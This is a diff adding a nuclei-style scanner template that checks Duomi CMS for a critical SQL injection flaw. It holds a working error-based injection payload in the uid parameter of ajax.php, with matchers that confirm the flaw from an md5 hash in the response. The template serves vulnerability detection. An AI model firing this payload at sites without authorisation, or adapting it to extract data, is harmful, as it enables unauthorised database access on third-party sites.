@@ -1,0 +1,32 @@
+id: duomicms-sql-injection
+name: Duomi CMS - SQL Injection
+author: pikpikcu
+severity: critical
+description: Duomi CMS contains a SQL injection vulnerability. An attacker can possibly obtain sensitive information from a database, modify data, and execute unauthorized administrative operations in the context of the affected site.
+tags:
+- duomicms
+- sqli
+- vuln
+- nuclei
+references:
+- https://redn3ck.github.io/2016/11/01/duomiCMS/
+info:
+  cwe-id: CWE-89
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /duomiphp/ajax.php?action=addfav&id=1&uid=1%20and%20extractvalue(1,concat_ws(1,1,md5(999999999)))
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25b
+  - type: status
+    status:
+    - 200
